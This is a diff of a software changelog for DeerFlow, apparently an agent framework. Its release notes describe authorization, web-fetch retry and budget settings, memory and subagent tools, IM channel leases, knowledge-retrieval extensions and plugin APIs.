+- **authz:** Add `ActivationDecisions`, a construction-enforced async decision
+  batch that closes the "miss falls back to sync" failure family. The async
+  decision map was a plain `dict | None`, so a per-step miss on an async path
+  silently fell back to the synchronous `authorize()` from a worker thread —
+  the wrong API for loop-affine providers, and under `fail_closed: false` a
+  provider error there flipped a denial into an allow. A covered name returns
+  the batched decision; a miss resolves per the configured provider-error
+  policy (fail-closed denies, fail-open allows) with a loud warning naming the
+  skill and never touches a provider; `None` remains the sync-chain signal;
+  and an empty candidate set yields an empty batch, not `None`, so an
+  unexpected consumer name still fails per policy. `get_or_none` lets
+  publishers distinguish "uncovered" from `False`. Both `_activation_allowed`
+  helpers (`SkillActivationMiddleware`, `SkillToolPolicyMiddleware`), their
+  collectors and the render-decision publisher migrate to the type;
+  sync-chain behavior is unchanged. ([#6508])
+
+- **jina:** Add an opt-in, process-local request admission budget for the Jina
+  web fetch provider. Retry, `Retry-After` and response-size controls existed,
+  but concurrent callers could still enter the HTTP transport without any
+  shared in-flight limit. New `request_admission` settings cap the maximum
+  active physical HTTP attempts, bound the FIFO waiting queue and cap the
+  maximum queue wait; the feature stays disabled until explicitly configured,
+  the policy is shared across Jina callers, threads and event loops in a
+  process, and it is frozen once enabled (changing it requires a process
+  restart). A permit is held through the HTTP request, response consumption
+  and response-stream close, released before retry backoff and readability
+  extraction, and reacquired for each retry; queue-full, wait expiry,
+  cancellation and cross-loop wakeups release the permit without leaking or
+  retrying the local admission failure, and queue time consumes the original
+  retry budget. The model-facing `web_fetch` schema is unchanged. ([#6489])
+
+- **serper:** Opt-in bounded transient retries for Serper web and image
+  search. New `max_retries` (default `0`, maximum `3`) and
+  `retry_budget_seconds` settings; search stays single-attempt unless
+  configured. Retries cover only connection errors, 502/503/504 responses,
+  and 429s carrying a valid `Retry-After`; authentication errors, permanent
+  statuses, read/write timeouts and invalid JSON remain terminal. The
+  original query, time range, domain filters, request body and API key are
+  preserved across attempts and the public tool argument schemas are
+  unchanged. HTTP-date retry headers are parsed strictly, including valid
+  asctime dates. `retry_budget_seconds` bounds whether another attempt is
+  scheduled, not an in-flight request, and enabling retries may consume
+  additional Serper quota. ([#6456])
+
+- **memory:** Tool-mode agents can read a known fact directly by ID with
+  `memory_get(fact_id)`, which returns one complete fact from the current
+  runtime user and agent scope through `MemoryManager.get_memory`. Missing
+  and out-of-scope IDs return the same not-found error, and unsupported
+  reads and named-agent scopes are rejected; search remains the entry point
+  when the ID is unknown. The tool is registered with static guidance,
+  README and module-documentation updates; middleware mode is unchanged,
+  and the implementation selects the fact from the existing scoped memory
+  document rather than adding a storage-level point read. ([#6443])
+
+- **examples:** The extension example middleware summarizes tool call
+  outcomes and elapsed time. Synchronous and asynchronous calls are observed
+  at the existing `TOOL_VISIBLE` boundary, and the stats response gains
+  fixed `tool_outcomes` counters plus `tool_duration_samples` and
+  `tool_duration_total_ms` alongside the existing fields. The downstream
+  handler is called once and its result or exception propagated unchanged:
+  returned error messages count as `returned`, escaping graph interrupts as
+  `raised`, and cancellation (`asyncio.CancelledError`) as `cancelled`.
+  Task statistics merge once at finalization, so duplicate stops no longer
+  increment task totals twice, and outcome counters and duration samples
+  update together under a lock. ([#6430])
+
+- **subagents:** Durable subagent batches gain bounded same-thread result
+  inspection. While durable batch tools are enabled, `read_batch_result`
+  reads one stable item position owned by the current user in the current
+  thread; model arguments cannot select a user or thread, and private
+  prompts, execution context and lease fields are excluded. A result
+  document carries the stored report, execution/error state and separate
+  acceptance criteria and verdict, returned in bounded windows (default
+  4,000 characters, requested maximum 8,192, the complete escaped response
+  under 10,000) with continuation by exact character offsets and a content
+  revision; a changed completion, retry or cancellation state returns
+  `restart_required` instead of mixing attempts, and windows are
+  concatenated before the document is parsed. The tool is wired into Gateway
+  assembly and explicit SDK runtime binding; bulk results remain in the
+  authorized JSONL export. ([#6416])
+
+- **subagents:** Durable knowledge-research results now retain their RAG
+  evidence. A successful item stores a bounded
+  `result_artifact.knowledge_sources` snapshot alongside the report in the
+  lease-fenced successful-result transaction, so the owner can resolve a
+  `#knowledge-<id>` citation to the original whole excerpt, source ID and
+  dataset/document/chunk locator and pages through the existing owner- and
+  thread-authorized `results.jsonl` export, even after a Gateway restart or
+  a provider content change. Only captured RAGFlow sources cited by
+  complete citations in the capped report are selected, including sources
+  forwarded by a delegated `task`; the snapshot is bounded separately by
+  `subagent_batches.max_result_chars` on top of the report limit, and
+  skipped excerpts are reported via `omitted_count`. Migration
+  `0033_batch_result_artifact` adds the nullable column; legacy results
+  export `result_artifact: null`, failed, cancelled and superseded attempts
+  publish nothing, and explicit retries clear previous snapshots. Compact
+  item and progress responses and batch-panel previews do not include the
+  snapshot. ([#6413])
+
+- **wizard:** Opper joins the setup wizard's LLM providers next to
+  OpenRouter. Opper (opper.ai) is an EU-hosted AI gateway exposing 700+
+  models from 50+ providers behind one OpenAI-compatible API; the entry
+  uses `langchain_openai:ChatOpenAI` against `https://api.opper.ai/v3/compat`
+  with the `OPPER_API_KEY` env var. Models use Opper's bare model ids:
+  `claude-sonnet-4-6` (default), `gpt-5.5`, `gemini-3.8-flash` and
+  `gpt-5.4-mini`. ([#6399])
+
+- **authz:** Custom roles configured in the RBAC provider can now be
+  assigned to authenticated users through an admin API. `User.system_role`
+  was pinned to `Literal["admin", "user"]` at the API layer, so roles
+  declarable in YAML were unreachable for real web users even though the
+  database column already stores a plain string; it now accepts any
+  non-empty string, and the empty string is still rejected because it would
+  silently fall through to `default_role`. The new `known_roles` property on
+  `RbacAuthorizationProvider` and the Gateway's `assignable_role_names()`
+  define the assignable set: built-ins (`admin`/`user`) plus the provider's
+  configured role names, built-ins only for custom providers with no
+  enumerable role surface. The admin-only `/api/v1/admin/users` routes list
+  users with their system role and assign a role by `PATCH /{user_id}` —
+  unknown names get `422`, missing users `404`, and the last remaining admin
+  cannot be demoted (`409`, bootstrap lockout protection). Enforcement is
+  unchanged: the assignment only changes which role the principal carries;
+  `@require_permission` guards and provider decisions remain the single
+  enforcement points. ([#6382])
+
+- **jina:** Jina web fetch gains an opt-in response byte budget. The tool
+  buffers a complete response before extracting an article and truncating
+  the final Markdown, so the output limit does not constrain what is
+  consumed before extraction. The new optional `max_response_bytes`
+  web_fetch configuration key streams content-decoded bytes, accepts
+  exactly the limit, and stops and closes the response on excess with a
+  body-free Error — never a partial success, never extraction of oversized
+  content, never a retry of a size failure. Omitted or null preserves
+  today's behavior; enabled values must be positive integers (booleans
+  excluded). The cap applies to every response status and resets per
+  response; text encoding, proxy/auth configuration, the tool schema, final
+  output truncation, cancellation and existing retry deadlines are
+  preserved, and the documentation states it is not a hard bound on process
+  memory, HTTPX decompressor allocations or wire-byte bandwidth. ([#6373])
+
+- **jina:** Jina web fetch honors provider-directed `Retry-After` recovery
+  within its existing attempt and total-time limits. With retries enabled, a
+  valid `Retry-After` on HTTP 503 sets the wait (missing or malformed hints
+  keep the jittered backoff), and HTTP 429 is retried only when it carries a
+  valid recovery hint — otherwise the original error is returned. Accepted
+  hints cover non-negative integer seconds and HTTP dates including obsolete
+  forms, and past dates and very large delays are handled without falling
+  back to an early retry. The client waits for the greater of local pacing
+  and the server floor, and returns the last HTTP error without another
+  request when the required wait cannot fit the remaining budget. The
+  default single attempt, cancellation, proxy settings, unhinted retries and
+  the model-facing tool schema are unchanged, and no configuration fields or
+  dependencies are added. ([#6352])
+
+- **agents:** Custom Agent definitions can now be shared as portable
+  packages. The Gateway exports a versioned `deerflow.custom-agent` JSON
+  package containing the portable Agent definition and SOUL, and import
+  creates the Agent in the effective user's configured file or SQL store
+  with an optional local rename, validating format, version, name and
+  model, rejecting unknown fields and returning `409` instead of
+  overwriting a name collision. Packages preserve model, tool group, MCP,
+  skill, knowledge, sub-agent, reasoning and memory-policy settings, and
+  deliberately exclude memory contents, conversations, credentials,
+  runtime state and the operator-owned GitHub installation binding. The
+  Agents gallery adds "Import Agent" with a rename dialog and per-card
+  "Export Agent" downloads, with English and Chinese copy, and the
+  documentation records the interchange contract and security boundary.
+  ([#6127])
+
+- **agents:** The `history_search` tool returns a hit-centered excerpt with
+  source offsets instead of the first 600 characters of the matched source,
+  so a keyword at offset 5000 no longer leaves the caller reading unrelated
+  opening text. Each result carries `excerpt_start` and `excerpt_end` as
+  zero-based, half-open Unicode character offsets into the readable source
+  (`source_text[start:end] == excerpt`), and `excerpt_start` can be passed
+  directly to `history_read`. One excerpt of at most 600 characters is
+  built around the earliest locatable query-term match, shifted at source
+  boundaries; casefolded positions map back to original characters,
+  including length-changing Unicode folds, and archived sources reuse their
+  indexed token spans. An `excerpt_match` flag marks the fallback where a
+  complete match cannot be located or cannot fit, returning the source
+  opening without implying that it contains the hit, and duplicate archived
+  versions and active/archive overlap align with the source version
+  `history_read` selects, including its truncation flag. Query semantics,
+  ranking, the eight-result limit, role filtering, source IDs, checkpoint
+  reachability and user/thread isolation are unchanged; task continuity
+  stays disabled by default. ([#6008])
+
+- **search:** An opt-in Webz News Search provider plugs into the existing
+  `web_search` interface and the setup wizard, replacing the separate MCP
+  configuration and provider-specific tool name Webz users previously
+  needed. Configured with `WEBZ_API_KEY` or a tool-level key, it uses
+  HTTPS bearer authentication, a 30-second timeout, sanitized errors and
+  normal cancellation propagation, and supports result count, publication
+  dates, language, country, source domains, sentiment and category filters
+  (`time_range` maps to a UTC lower date bound; explicit `published_from`
+  takes precedence). Explicit caller result counts beat the configured
+  default, and the normalized page reports its count as `returned_results`
+  because Webz's own `total_results` is capped at the requested `k` and
+  does not imply a search-wide total. Malformed individual entries are
+  skipped with index-only warnings while valid articles are retained, and
+  invalid envelopes or all-invalid pages are rejected. The web-search step
+  renders source titles and links from Webz's
+  `{ query, returned_results, results }` envelope as well as legacy
+  arrays, through the existing URL scheme allowlist, and skips entries
+  without string titles and URLs that previously threw during rendering.
+  Setup and doctor integration, example configuration and README guidance
+  are included; the default provider is unchanged. ([#5880])
 
 #### Scheduler
 
@@ -208,6 +5204,28 @@ This release closes that milestone with **439 merged pull requests**.
 
 #### Agents & runtime
 
+- **context:** Accept bounded `context.client` names, capability flags and
+  preferences on Gateway run requests. The lead agent receives sanitized,
+  untrusted hints in a transient user-role `<client_context>` block for choosing
+  output formats; hints do not grant permissions or persist into checkpoints
+  or run-config echoes. PII redaction applies when enabled. ([#7051])
+
+- **sandbox:** Add default-off `sandbox.prewarm` for managed asynchronous AIO
+  runs and native subagents, overlapping authorized acquisition with the first
+  model response. Existing execution leases own and drain pending acquisition;
+  direct SDK graphs and other providers retain lazy behavior. Lifecycle
+  benchmarks now distinguish real resource cleanup and concurrent pressure
+  from successful measurements. ([#6998])
+
+- **acceptance:** Add `file:<path> csv-columns:["id","name"]` criteria for
+  delegated tasks and batches. Check exact required header names in any order
+  through authorized, bounded reads; malformed headers fail, unavailable or
+  incomplete evidence stays unverified, and data rows are not validated. ([#6714])
+
+- **agents:** Add a configured tool-group catalog and tri-state Custom Agent
+  tool-access controls. Preserve unavailable selections for removal and submit
+  only edited fields to avoid overwriting concurrent settings changes. ([#6630])
+
 - **goal:** A met chat goal is now recorded on the thread, and the history
   head keeps goal state. When the evaluator finds a goal met, the checkpoint
   that clears it also writes a new `goal_outcome` channel: the objective, when
@@ -285,6 +5303,7 @@ This release closes that milestone with **439 merged pull requests**.
   binding, and regenerate/resume retain the source turn's accepted scope.
   This is a default, not an access-control policy: operator allowlists and
   dataset availability are still enforced. ([#5579])
+
 - **config:** Operators can now overlay core system prompts without source
   patches. `lead_prompt_overlay.prepend/append` wraps the assembled lead
   prompt, `subagents.agents.<name>.prompt_overlay` extends built-in and
@@ -351,6 +5370,24 @@ This release closes that milestone with **439 merged pull requests**.
   redis` or `DEER_FLOW_STREAM_BRIDGE_REDIS_URL` (docker-compose and the Helm
   chart already inject it). ([#6328])
 
+- **dev:** `scripts/dev_multi_instance.sh` (`make dev-multi`, `make dev-multi-check`,
+  `make dev-multi-down`) runs two Gateways as one local multi-instance cluster:
+  throwaway Postgres and Redis containers on loopback, Gateway A on port 8001 and
+  Gateway B on 8011 sharing one `DEER_FLOW_HOME` and generated `AUTH_JWT_SECRET`,
+  `DEER_FLOW_INTERNAL_AUTH_TOKEN` and `DEER_FLOW_CREDENTIALS_KEY` values, each with
+  its own DeerMem retrieval index, and an optional round-robin nginx on port 2027.
+  The config is the developer's own `config.yaml` (or `config.example.yaml`) plus
+  the settings the multi-instance startup gate requires; settings the gate refuses
+  are changed and reported, and the checkpointer, Redis endpoints, DeerMem and
+  blob data roots and local AIO sandbox container prefix the config names are
+  redirected into the harness (a non-DeerMem memory backend is used as
+  configured). Containers are labelled with the state dir that owns them and
+  removed with their volumes; a failed `up` tears down what it started. `check`
+  automates the scriptable cross-instance checks: readiness, shared sessions and
+  internal token, thread, upload and artifact visibility, skill toggles, nginx
+  balancing, and SSE `Last-Event-ID` resume across instances. See "Local
+  two-Gateway harness" in `backend/docs/CONFIGURATION.md`. ([#6613])
+
 - **config:** `DEER_FLOW_ENV_FILE` selects one explicit UTF-8 dotenv file for the backend at
   startup, shared by configuration loading, authentication startup, and the debug entry
   point; relative paths resolve from the backend process working directory, existing process
@@ -386,6 +5423,7 @@ This release closes that milestone with **439 merged pull requests**.
   `<memory>` injection gains a `Thinking Style:` line (plus optional
   `category: cognitive` facts), and the field is editable in Settings → Memory
   and exposed through the Gateway memory API. ([#3182])
+
 - **memory:** The sample-memory loader can now bulk-load registered users.
   It previously wrote the legacy shared memory path while authenticated users
   read per-user storage, so a successful load still left Settings showing no
@@ -394,6 +5432,7 @@ This release closes that milestone with **439 merged pull requests**.
   from the configured persistent database and backs up each user's existing
   memory before replacing it. Non-persistent database modes are rejected.
   ([#4066])
+
 - **memory:** Memory search and injection can rank candidates by lexical relevance
   instead of confidence alone. Confidence-only injection could prefer unrelated
   facts over ones useful to the current task; opt-in `retrieval_relevance_enabled`
@@ -402,6 +5441,7 @@ This release closes that milestone with **439 merged pull requests**.
   vector storage, or persisted-format changes; the tokenizer handles CJK bigrams
   without new dependencies. Legacy `get_context` implementations keep working.
   ([#5251])
+
 - **memory:** Add an opt-in tolerant `MarkdownMemoryStorage`
   (`memory.storage_class: markdown`) for the user-memory summary store. Corrupt
   or partially written files no longer raise `MemoryStorageCorruption` and crash
@@ -410,6 +5450,7 @@ This release closes that milestone with **439 merged pull requests**.
   still loads. The on-disk JSON format and the JSON UI are unchanged, and writes
   remain journaled JSON — this ships read-path tolerance only; a full Markdown
   write path is a follow-up. ([#5545])
+
 - **memory:** Add a deterministic DeerMem scope-isolation benchmark under
   `backend/scripts/benchmark/deermem_scope_isolation`. The opt-in
   validate/run/report workflow exercises lifecycle durability, concurrent
@@ -450,6 +5491,23 @@ This release closes that milestone with **439 merged pull requests**.
 
 #### Knowledge & retrieval
 
+- **knowledge:** Add an independently installable, read-only WeKnora extension
+  using the shared catalog, scope, retrieval and citation pipeline. Explicit
+  endpoint/tenant and DeerFlow-user bindings constrain access; verified
+  evidence and document/base validation preserve attribution. Supports
+  WeKnora v0.8.3 without impersonating individual upstream users. ([#6950])
+
+- **knowledge:** Decouple read-only provider catalogs and scope selection from
+  RAGFlow through extension API 0.2.7 provider registration, capability checks
+  and immutable run snapshots. Registered providers use the stable
+  `knowledge_search` interface and shared source artifacts. ([#6904])
+
+- **knowledge:** Introduce provider-independent read-only retrieval results,
+  capabilities and shared source evidence. LightRAG and RAGFlow can use unified
+  citations while complete native RAGFlow snapshots remain compatible;
+  attribution survives budgets, delegation and replay, and caller-forged source
+  keys are stripped at Gateway boundaries. ([#6716])
+
 - **knowledge:** Custom-agent chats can scope RAGFlow retrieval per message. An
   opt-in Knowledge selector picks all operator-approved datasets, specific
   datasets/files, or no retrieval for one turn; the choice is stored as a
@@ -458,6 +5516,7 @@ This release closes that milestone with **439 merged pull requests**.
   batch subagents — out-of-allowlist selections fail closed, and scope ids never
   reach model inputs or tracing. Off by default via
   `knowledge_base.scope_selection_enabled` (config version 41). ([#5238])
+
 - **ragflow:** RAGFlow retrieval results now carry verifiable source citations.
   Clicking an inline knowledge citation, a document-title link in Sources, or
   the answer's knowledge sources list opens the retrieved excerpt, dataset and
@@ -471,6 +5530,7 @@ This release closes that milestone with **439 merged pull requests**.
   display as unavailable. These are retrieval-time evidence snapshots, not a
   live full-document viewer; existing direct `knowledge_search()` callers keep
   the string return type. ([#5551])
+
 - **community:** The image search tool exposes the `color` and `license_image`
   filters. Both were wired into the request path but unreachable from the tool
   signature, so agents could not narrow results to a palette or to
@@ -506,10 +5566,31 @@ This release closes that milestone with **439 merged pull requests**.
 
 #### Models & integrations
 
+- **decisions:** Add an opt-in OpenAI Decisions backend for the existing tool
+  risk gate, memory pre-screen and signal-classification slots. Configure the
+  adapters through their existing `use:` paths with an explicit model; they
+  retain the current thresholds, failure policies, audit and bounded transport
+  behavior. ([#7127])
+
+- **wizard:** Add an opt-in API Route gateway preset at
+  `https://global.api-route.com/v1`, using `API_ROUTE_API_KEY` and the existing
+  ChatOpenAI integration with a `gpt-6.1-sol` default. ([#6579])
+
+- **models:** Register admin-managed models through provider presets, model
+  IDs and API keys, with optional custom endpoints and advanced capabilities.
+  Preserve encrypted credentials, config-defined names and optimistic revision
+  checks, and refresh chat and Agent pickers after changes. ([#6757])
+
+- **serper:** Support `SERPER_BASE_URL` for compatible web and image search
+  endpoints, appending the original routes to the configured base and keeping
+  `SERPER_API_KEY`, payloads and result parsing unchanged. An unset or empty
+  override retains the existing endpoints. ([#6483])
+
 - **community:** New Unbrowse `web_fetch` provider - returns a page as
   markdown over plain HTTP, or through Unbrowse's hosted cloud browser for
   JavaScript-heavy pages (`render: auto|never|always`). One JSON-RPC POST per
   fetch, no new dependencies. ([#5981])
+
 - **models:** Administrators can manage shared models from Settings → Models
   without editing server configuration. New administrator-only
   `GET/PUT /api/managed-models` and `POST /api/managed-models/test` endpoints
@@ -519,6 +5600,7 @@ This release closes that milestone with **439 merged pull requests**.
   to new effective configuration snapshots; YAML profiles remain read-only and
   win name conflicts. The first version supports OpenAI-compatible Chat
   Completions endpoints; existing model authorization still applies. ([#5596])
+
 - **models:** Add a declarative reasoning capability contract for model profiles. A
   model can declare an optional `reasoning:` block (`thinking:
   unsupported|optional|required`, `on_disable_request`, `dialect`, `history`, and
@@ -569,12 +5651,73 @@ This release closes that milestone with **439 merged pull requests**.
 
 #### Channels
 
+- **channels:** Generalize explicit proactive group targets to Feishu, QQ and
+  WeCom, and add opt-in IM notices for ordinary web/background run completion,
+  terminal failure and human-input waits. Reuse owner preferences, bindings
+  and the notification outbox; runtime event toggles are off by default, goal
+  completion requires a satisfied verdict, and already-answered prompts are
+  dropped before sending. Personal WeChat delivery stays personal-only.
+  ([#6903])
+
+- **channels:** Add shared notification preferences for connected Feishu,
+  WeCom, WeChat and QQ, plus proactive private WeChat/QQ delivery. Muting
+  cancels pending/retrying outbox rows atomically, and re-enabling does not
+  release the old backlog. WeChat requires valid owner/bot conversation context;
+  QQ delivery requires a non-empty platform message-ID acknowledgment. ([#6850])
+
+- **feishu:** Let scheduled tasks explicitly select one additional bound group
+  for notifications through the existing outbox. Omitted destinations preserve
+  the selection, `null` clears it, and send-time ownership/binding checks do
+  not fall back to another group. ([#6762])
+
+- **feishu:** Deliver scheduled results and lifecycle notices to bound users
+  as Markdown cards. Verified private-chat bindings supply the destination;
+  group or legacy chat IDs are not guessed into private recipients. ([#6753])
+
+- **channels:** IM channels can run on several Gateway instances. With
+  `channels.leader_lease` active (`auto`, the default, follows the
+  multi-process signal), each provider's platform connection belongs to the
+  one instance holding its row in the new `channel_leases` table (migration
+  `0042_channel_leases`): a single upsert decides ownership against the
+  database clock, renewals carry a fencing epoch, and the holder stops its
+  transport on its own monotonic deadline before a peer may connect, so a
+  stalled database cannot leave two Telegram pollers or two Discord sessions
+  running. A crashed holder is replaced within `lease_seconds + grace_seconds`
+  plus one renewal interval; a cleanly stopped one releases and hands over on
+  the peer's next tick, and a transport whose stop timed out keeps its lease
+  until it expires. GitHub webhooks, the message bus and the manager stay on
+  every instance. `GET /api/channels/` reports each provider's `leader`, and
+  `running` reflects the holder's transport on every instance, so the web UI's
+  provider list and connect flow work wherever the load balancer sends them;
+  scheduled-task IM notifications are claimed only by the provider's holder.
+  The startup gate now recommends `auto`/`true` when it refuses `enabled:
+  false`, and refuses an explicit `enabled: true` without a SQL database.
+  Credentials saved from the web UI still reach the holder only when it next
+  starts the channel, and a failover cancels the IM replies in flight. ([#6843])
+
+- **channels:** New `channels.leader_lease` section (`enabled: auto|true|false`,
+  `lease_seconds`, `grace_seconds`; startup-only), reserved for the per-provider
+  leader lease that will give one Gateway instance each IM platform connection
+  (the transport ownership itself ships separately; until then keep one
+  instance while channels are enabled). The
+  multi-process startup gate now refuses `enabled: false` while an IM channel
+  other than GitHub is enabled under `channels.*` or connectable through
+  `channel_connections`, naming the providers and only the remedies that work
+  today, and a malformed
+  block is refused on every topology. `auto` follows the multi-process signal, so
+  a single instance is unchanged. `ChannelService` no longer treats the block as
+  a provider, and the two-Gateway harness leaves it alone. `config_version` 60;
+  the Helm chart and docs keep the "keep 1 replica while channels are enabled"
+  guidance but no longer rely on that comment alone: the gate now enforces the
+  disabled-lease case. ([#6746])
+
 - **channels:** WeChat can be connected by scanning a QR code from the web UI.
   The connection dialog in the sidebar and Settings gains QR login with
   progress, pairing-code input, expiry and retry states, and a "Scan again"
   option that preserves an unexpired binding command; credentials are saved on
   the backend and only the WeChat channel restarts. New WeChat connections
   default to QR login, with manual token entry still available. ([#5582])
+
 - **scheduler:** Push scheduled-task outcomes to the owner's bound
   IM identities via a durable `notification_deliveries` outbox and
   `NotificationDeliveryWorker`. Activates only when `channel_connections.enabled`
@@ -601,6 +5744,7 @@ This release closes that milestone with **439 merged pull requests**.
   unfiltered, and provider resolution errors follow `authorization.fail_closed`.
   Admin management endpoints stay `require_admin_user`-gated; runtime activation
   authorization remains #4541's layer. ([#5489])
+
 - **middleware:** Add deterministic, opt-in PII redaction for model-bound context
   (`pii_redaction.enabled`, default off). `PiiRedactionMiddleware` rewrites PII in
   genuine user messages and remote-content tool results (same allowlist as the
@@ -611,6 +5755,7 @@ This release closes that milestone with **439 merged pull requests**.
   per model call with value-deduplicated counters), externalized tool-output copies hold
   redacted text too, and subagents inherit the middleware automatically. Raw text stays
   in thread state; default behavior is unchanged. ([#5527])
+
 - **frontend:** Gate composer send on the `runs:create` permission. Both chat routes
   resolve `canCreateRuns` and the shared composer checks it at the top of
   `submitThreadMessage`, the single choke point for the submit button, Enter-to-send,
@@ -619,6 +5764,7 @@ This release closes that milestone with **439 merged pull requests**.
   draft text kept for retry; while streaming the button remains the `runs:cancel` stop
   affordance as before. Absent or null permission lists stay permissive for mixed
   deployments. Mirrors the stop gating from #5294. ([#5528])
+
 - **guardrails:** New opt-in TypeSafe (Jev) risk gate for tool calls,
   `deerflow.guardrails.typesafe:TypeSafeGuardrailProvider`, selected through
   `guardrails.provider.use`. Each probed call sends one yes/no question with the
@@ -629,6 +5775,7 @@ This release closes that milestone with **439 merged pull requests**.
   network requests; provider errors follow `guardrails.fail_closed`. This is the
   only guardrail provider that sends tool arguments to a third party — assess
   egress before enabling. `config_version` moves 46 → 47. ([#5712])
+
 - **authz:** Gate plugin actions and management operations through the
   configured authorization provider. `POST /api/plugins/{ns}/actions/{name}`
   now requires a `plugin_action`/`invoke` decision on `<ns>/<action>`, checked
@@ -644,6 +5791,43 @@ This release closes that milestone with **439 merged pull requests**.
 
 #### Extensions & plugins
 
+- **workflows:** Add explicit, authenticated restart recovery for compatible
+  single-Gateway workflows. A persisted bridge journal replays confirmed
+  requests and results, rechecks session permissions and compatibility, and
+  requires reconciliation for uncertain child admissions instead of silently
+  dispatching them again. Recovery does not approve pending human output. ([#7075])
+
+- **skills:** Add guarded evolution host APIs for trusted learning extensions,
+  including bounded completed-run evidence and source-bound skill mutation
+  capabilities in extension API 0.2.7. Explicit operator grants enable immutable
+  staging, validation, compare-and-swap publication, revert and crash recovery
+  for the body/description of existing enabled custom skills. Automatic
+  publication supports POSIX single-host local storage only; no learning
+  plugin or review UI is included. ([#5645])
+
+- **workflows:** Add immutable named definitions, persisted owner approvals,
+  live-process human checkpoints and versioned artifact byte snapshots.
+  Preview, approval and downstream reads use the reviewed bytes, while
+  run-bound configuration evidence records actual Agent assembly without
+  exposing credentials or raw prompts. ([#6920])
+
+- **workflows:** Add the default-disabled Script workflows extension for
+  sequencing, branching and bounded parallel Agent runs. A capability-restricted
+  QuickJS subprocess has no ambient credentials, filesystem or network access;
+  owner-scoped records and launch/inspect/cancel tools support the localized
+  workflow page and explicit reconciliation of uncertain admissions. ([#6858])
+
+- **extensions:** Let ModelTool plugins opt into
+  `response_format="content_and_artifact"` with `PluginToolResult`, preserving
+  structured evidence separately from model-visible text. Validate and snapshot
+  content/artifact within one 64 KiB UTF-8 JSON limit while retaining default
+  JSON-return compatibility and host-bound identity. ([#6861])
+
+- **extensions:** Add Agent Teams history pages, finished-result search and
+  bounded result reads that remain available after message rotation or service
+  restart. Owner-scoped, query-bound cursors and truncation provenance support
+  retrieval without admitting another Agent run. ([#6793])
+
 - **plugins:** Full-stack plugin APIs and a bookmark example package. A
   deployment-installed Python extension can now ship its own browser page,
   conversation actions and model tools: `registry.plugin(PluginContribution(...))`
@@ -652,6 +5836,7 @@ This release closes that milestone with **439 merged pull requests**.
   `/api/plugins`, and the frontend loads plugin pages, workspace pages and
   conversation actions at runtime. The `deerflow-extension-bookmarks` example
   exercises the path end to end; no plugin ships enabled by default. ([#5647])
+
 - **plugins:** Support manifests and static asset directories for full-stack
   plugins. `BrowserAssets(module, root, manifest="ui_manifest.json")`
   (extension-api 0.2.3) joins `BrowserModule`: a versioned manifest names the
@@ -660,6 +5845,7 @@ This release closes that milestone with **439 merged pull requests**.
   policy, and immutable caching. Packaged entries load as native credentialed
   module graphs, so a plugin can split its JavaScript and resolve CSS/images
   with relative imports; existing inline modules keep working. ([#5685])
+
 - **extensions:** Extension routes can request a run-evidence reader bound to
   the authenticated request user. New `resolve_run_evidence_reader(request)` /
   `require_run_evidence_reader(request)` APIs return an immutable user-scoped
@@ -667,6 +5853,7 @@ This release closes that milestone with **439 merged pull requests**.
   scope-bound cursor validation preserved. The existing global reader stays
   available to trusted Gateway-lifetime services.
   `deerflow-extension-api` is bumped to 0.2.2. ([#5727])
+
 - **plugins:** New standalone `deerflow-extension-jev-context` example plugin
   (`community.jev-context`) prunes stale tool results from long conversations.
   Through the lead agent's `before_model`/`abefore_model` hooks it asks Jev
@@ -676,6 +5863,7 @@ This release closes that milestone with **439 merged pull requests**.
   environment-only Jev key; failed requests preserve the original history.
   Pruning is lossy and persists in graph state — disabling the plugin does not
   restore omitted text. ([#5731])
+
 - **plugins:** New standalone `deerflow-extension-jev-classify` example plugin
   (`community.jev-classify`) contributes a `classify_texts` model tool that
   labels `{id, text}` items against 2-32 caller-supplied categories and returns
@@ -684,6 +5872,7 @@ This release closes that milestone with **439 merged pull requests**.
   endpoint asked for a validated JSON label list. Calls are batched (default 10
   per request) with bounded concurrency and a 25s deadline; failures are
   explicit per item, and nothing is retried. ([#5735])
+
 - **extensions:** Packaged extensions can now invoke the host model under
   operator-granted limits. `plugins[].host_access.model_invocation` maps
   logical roles to models with shared per-installation concurrency, bounded
@@ -692,6 +5881,7 @@ This release closes that milestone with **439 merged pull requests**.
   the host model factory and tracing with inline Draft 2020-12 schema
   validation in child processes; ungranted extensions still get `None`, and
   grants follow the restart-required plugin lifecycle. ([#5796])
+
 - **examples:** Add `deerflow-extension-jev-screening`, an opt-in packaged
   extension that flags injected instructions in fetched content as advisories.
   A `TOOL_VISIBLE` middleware classifies each text message in visible
@@ -765,6 +5955,7 @@ This release closes that milestone with **439 merged pull requests**.
   them as resume targets. The resume head, its ancestor chain, and checkpoints
   with live pending-writes rows are protected. No production trigger yet — the
   invocation wiring lands separately. ([#5308])
+
 - **storage:** Add a content-addressed blob store contract (`deerflow/storage/`),
   the storage-abstraction half of #4189 item 2. `BlobRef` (sha256, size, kind,
   content type) plus a tiered `BlobStore` interface ship with a `local_fs` default
@@ -830,8 +6021,4009 @@ This release closes that milestone with **439 merged pull requests**.
   latest turn's edit pencil is shown disabled with a tooltip instead of hidden,
   and the message toolbar also appears on keyboard focus. A `/goal` refused
   because a run is still going keeps the draft and says so. ([#6556])
+### Changed
 
+- **tool output:** Superseded `write_file` payload elision is now opt-in. The
+  optimization remains available, but the default keeps model-bound history
+  append-only so later file actions do not invalidate provider prompt-cache
+  prefixes. ([#7319])
+
+- **skills:** Treat `allowed-tools` as non-enforced compatibility metadata.
+  Activating a skill no longer hides or blocks tools that Agent configuration
+  and host authorization already permit, including when the declaration is
+  empty. Parsing, validation, export, skill-activation permissions and the
+  existing secret and user isolation boundaries are retained. ([#6935])
 ### Fixed
+
+- **projects:** Drain the staging discard in `_convert_and_publish` through
+  `await_drained`, so repeated cancellation of the reader no longer abandons
+  the unlink worker while it still holds single-flight ownership, and route
+  `_remove_staging` through `cleanup_failed_atomic_write` so best-effort
+  cleanup warnings never replace the conversion's outcome — result, original
+  error, or cancellation. A leftover staging file stays for the retention
+  sweep, which retries it after its existing age guard. ([#7659])
+
+- **events:** Isolate `MemoryRunEventStore` records from callers by deep-copying
+  `content` and `metadata` on write and returning detached snapshots from `put`,
+  `put_batch`, `put_if_absent`, `list_messages`, `list_events`, and
+  `list_messages_by_run`. Previously a caller that mutated a write input or a
+  returned record — including nested values — changed stored events and all
+  later reads; the `RunEventStore` contract now documents the snapshot
+  guarantee so every backend must detach records too. ([#7423])
+
+- **benchmarks:** Reject negative and NaN sandbox idle-timeout values before
+  constructing any provider, and apply the same validation to BoxLite/AIO
+  health-check skip windows. Valid zero, positive, and positive-infinity values
